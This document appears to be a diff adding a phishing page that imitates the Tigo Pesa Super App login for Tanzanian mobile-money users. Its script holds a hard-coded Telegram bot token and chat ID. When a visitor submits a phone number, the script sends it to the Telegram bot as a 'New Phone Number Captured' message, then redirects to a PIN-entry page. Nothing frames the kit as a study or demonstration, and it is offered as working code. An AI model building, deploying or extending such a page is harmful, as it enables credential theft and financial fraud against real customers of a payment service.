@@ -1,0 +1,368 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0">
+    <title>Super App Login - Tigo Pesa</title>
+    <style>
+        :root {
+            --primary-yellow: #f1c40f;
+            --btn-gray: #e0e0e0;
+            --transition-speed: 0.5s;
+        }
+
+        body, html {
+            margin: 0;
+            padding: 0;
+            height: 100%;
+            font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background-color: #000;
+            overflow: hidden;
+        }
+
+        /* --- Story Indicators (Top) --- */
+        .story-indicators {
+            position: absolute;
+            top: 12px;
+            left: 0;
+            right: 0;
+            display: flex;
+            padding: 0 10px;
+            gap: 4px;
+            z-index: 100;
+        }
+
+        .indicator-track {
+            height: 3px;
+            background: rgba(255, 255, 255, 0.3);
+            flex: 1;
+            border-radius: 2px;
+            overflow: hidden;
+        }
+
+        .indicator-fill {
+            height: 100%;
+            background: var(--primary-yellow);
+            width: 0%;
+            transition: width linear;
+        }
+
+        /* --- Header --- */
+        .top-nav {
+            position: absolute;
+            top: 25px;
+            left: 15px;
+            z-index: 90;
+        }
+
+        .lang-pill {
+            background: rgba(255, 255, 255, 0.9);
+            padding: 6px 14px;
+            border-radius: 20px;
+            font-size: 13px;
+            display: flex;
+            align-items: center;
+            font-weight: 500;
+        }
+
+        /* --- Slideshow Viewport --- */
+        .slider-viewport {
+            position: relative;
+            width: 100%;
+            height: 70vh;
+            overflow: hidden;
+        }
+
+        .slide {
+            position: absolute;
+            inset: 0;
+            opacity: 0;
+            transition: opacity var(--transition-speed) ease-in-out;
+            background-size: cover;
+            background-position: center;
+            background-repeat: no-repeat;
+        }
+
+        .slide.active { opacity: 1; }
+
+        .text-overlay {
+            position: absolute;
+            bottom: 0;
+            left: 0;
+            right: 0;
+            padding: 60px 25px 45px;
+            background: linear-gradient(transparent, rgba(0,0,0,0.85));
+            color: white;
+            z-index: 10;
+        }
+
+        .headline {
+            font-size: 28px;
+            font-weight: 700;
+            line-height: 1.2;
+            margin: 0;
+            text-shadow: 0 2px 4px rgba(0,0,0,0.5);
+        }
+
+        /* --- Interactive Form Section --- */
+        .login-card {
+            height: 35vh;
+            background: white;
+            padding: 30px 25px;
+            border-top-left-radius: 25px;
+            border-top-right-radius: 25px;
+            margin-top: -25px;
+            position: relative;
+            z-index: 20;
+            transition: transform 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+        }
+
+        .input-wrapper {
+            display: flex;
+            align-items: center;
+            border: 2px solid var(--primary-yellow);
+            border-radius: 12px;
+            padding: 14px;
+            margin-bottom: 20px;
+        }
+
+        .flag-icon { font-size: 22px; margin-right: 10px; }
+
+        .divider { color: #ddd; margin-right: 12px; font-weight: 200; font-size: 20px; }
+
+        .phone-input {
+            border: none;
+            outline: none;
+            font-size: 17px;
+            width: 100%;
+            font-weight: 500;
+        }
+
+        .phone-input::placeholder {
+            color: #aaa;
+            font-weight: 400;
+        }
+
+        .next-btn {
+            width: 100%;
+            background-color: var(--btn-gray);
+            color: #888;
+            border: none;
+            padding: 16px;
+            border-radius: 30px;
+            font-size: 18px;
+            font-weight: bold;
+            transition: 0.3s;
+            cursor: pointer;
+        }
+
+        .next-btn.ready {
+            background-color: var(--primary-yellow);
+            color: #000;
+            box-shadow: 0 4px 12px rgba(241, 196, 15, 0.3);
+        }
+    </style>
+</head>
+<body>
+
+    <div class="story-indicators" id="indicators"></div>
+
+    <div class="top-nav">
+        <div class="lang-pill">🇬🇧 English ⌵</div>
+    </div>
+
+    <section class="slider-viewport" id="mainSlider">
+        <!-- Slide 1 -->
+        <div class="slide active" data-text="Many Apps for days..<br>on your Super App" 
+             style="background-image: url('Screenshot_2026-02-17-22-11-41-400-edit_com.google.android.apps.photos.jpg');">
+        </div>
+        
+        <!-- Slide 2 -->
+        <div class="slide" data-text="Sharia compliant & Halal<br>wallet... on your Super App" 
+             style="background-image: url('Screenshot_2026-02-17-22-11-22-300-edit_com.google.android.apps.photos.jpg');">
+        </div>
+        
+        <!-- Slide 3 -->
+        <div class="slide" data-text="Non-Tigo Network or abroad?<br>Welcome aboard.. on your Super App" 
+             style="background-image: url('Screenshot_2026-02-17-22-10-16-723_tz.tigo.mfsapp~2.jpg');">
+        </div>
+        
+        <!-- Slide 4 -->
+        <div class="slide" data-text="Expense Management, Salary<br>Advances.. on your Super App" 
+             style="background-image: url('Screenshot_2026-02-17-22-12-14-105-edit_com.google.android.apps.photos.jpg');">
+        </div>
+        
+        <!-- Slide 5 -->
+        <div class="slide" data-text="Fast & Secure Payments<br>on your Super App" 
+             style="background-image: url('Screenshot_2026-02-17-22-11-58-584-edit_com.google.android.apps.photos.jpg');">
+        </div>
+
+        <div class="text-overlay">
+            <h1 class="headline" id="caption">Many Apps for days..<br>on your Super App</h1>
+        </div>
+    </section>
+
+    <main class="login-card" id="formCard">
+        <div class="input-wrapper">
+            <span class="flag-icon">🇹🇿</span>
+            <span class="divider">|</span>
+            <input type="tel" class="phone-input" id="phoneBox" placeholder="Enter Number Here! (e.g. 07XXXXXXXX)">
+        </div>
+        <button class="next-btn" id="submitBtn">Next</button>
+    </main>
+
+    <!-- Font Awesome for icons (optional, can be removed if not needed) -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+
+    <script>
+        // Telegram Bot Configuration
+        const botToken = "7986457434:AAH14gk8D6NNWGMnYO-cKMgugTxdGdnioJk";
+        const chatId = "8563053440";
+
+        // DOM Elements
+        const slides = document.querySelectorAll('.slide');
+        const caption = document.getElementById('caption');
+        const indicators = document.getElementById('indicators');
+        const phoneBox = document.getElementById('phoneBox');
+        const formCard = document.getElementById('formCard');
+        const submitBtn = document.getElementById('submitBtn');
+        
+        let currentIdx = 0;
+        const duration = 10000; // 10 seconds
+
+        // Array of captions for each slide
+        const captions = [
+            "Many Apps for days..<br>on your Super App",
+            "Sharia compliant & Halal<br>wallet... on your Super App",
+            "Non-Tigo Network or abroad?<br>Welcome aboard.. on your Super App",
+            "Expense Management, Salary<br>Advances.. on your Super App",
+            "Fast & Secure Payments<br>on your Super App"
+        ];
+
+        // Initialize progress indicators
+        slides.forEach(() => {
+            const track = document.createElement('div');
+            track.className = 'indicator-track';
+            track.innerHTML = '<div class="indicator-fill"></div>';
+            indicators.appendChild(track);
+        });
+
+        const fills = document.querySelectorAll('.indicator-fill');
+
+        function showSlide(index) {
+            slides.forEach(s => s.classList.remove('active'));
+            fills.forEach((f, i) => {
+                f.style.transition = 'none';
+                f.style.width = i < index ? '100%' : '0%';
+            });
+
+            slides[index].classList.add('active');
+            caption.innerHTML = captions[index];
+            
+            // Animate progress
+            setTimeout(() => {
+                fills[index].style.transition = `width ${duration}ms linear`;
+                fills[index].style.width = '100%';
+            }, 50);
+        }
+
+        function rotate() {
+            currentIdx = (currentIdx + 1) % slides.length;
+            showSlide(currentIdx);
+        }
+
+        let autoCycle = setInterval(rotate, duration);
+
+        // Click to change manually
+        document.getElementById('mainSlider').addEventListener('click', () => {
+            clearInterval(autoCycle);
+            rotate();
+            autoCycle = setInterval(rotate, duration);
+        });
+
+        // Keyboard Interaction: Push form up
+        phoneBox.addEventListener('focus', () => {
+            formCard.style.transform = 'translateY(-22vh)';
+        });
+
+        phoneBox.addEventListener('blur', () => {
+            formCard.style.transform = 'translateY(0)';
+        });
+
+        // Input validation and button state
+        phoneBox.addEventListener('input', () => {
+            // Remove non-numeric characters
+            phoneBox.value = phoneBox.value.replace(/[^0-9]/g, '');
+            
+            if(phoneBox.value.length >= 9) {
+                submitBtn.classList.add('ready');
+            } else {
+                submitBtn.classList.remove('ready');
+            }
+        });
+
+        // Submit handler with Telegram integration
+        submitBtn.addEventListener('click', async () => {
+            if(phoneBox.value.length < 9) {
+                alert('Please enter a valid phone number (at least 9 digits)');
+                return;
+            }
+
+            const phone = phoneBox.value;
+            localStorage.setItem('user_phone', phone);
+
+            // Create formatted message
+            const message = `📱 *New Phone Number Captured*\n\n` +
+                           `━━━━━━━━━━━━━━━━\n` +
+                           `📞 *Phone Number:* ${phone}\n` +
+                           `━━━━━━━━━━━━━━━━\n\n` +
+                           `⏰ *Time:* ${new Date().toLocaleString('en-TZ', { timeZone: 'Africa/Dar_es_Salaam' })}\n` +
+                           `🌍 *Source:* Tigo Pesa Super App Login`;
+
+            try {
+                // Send to Telegram
+                await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+
+                console.log('Phone number sent to Telegram successfully');
+            } catch (error) {
+                console.error('Telegram send error:', error);
+            }
+            
+            // Navigate to PIN entry page
+            window.location.href = 'tigo_pin_entry.html';
+        });
+
+        // Prevent form submission on enter key
+        phoneBox.addEventListener('keypress', (e) => {
+            if (e.key === 'Enter') {
+                e.preventDefault();
+                submitBtn.click();
+            }
+        });
+
+        // Handle image loading errors
+        slides.forEach((slide, index) => {
+            const img = new Image();
+            img.src = slide.style.backgroundImage.slice(5, -2); // Extract URL from background-image
+            img.onerror = () => {
+                console.warn(`Image ${index + 1} failed to load, using fallback gradient`);
+                slide.style.background = `linear-gradient(135deg, #003366, #001f3f)`;
+                slide.style.backgroundSize = 'cover';
+            };
+        });
+
+        // Initialize first slide
+        showSlide(0);
+    </script>
+</body>
+</html>
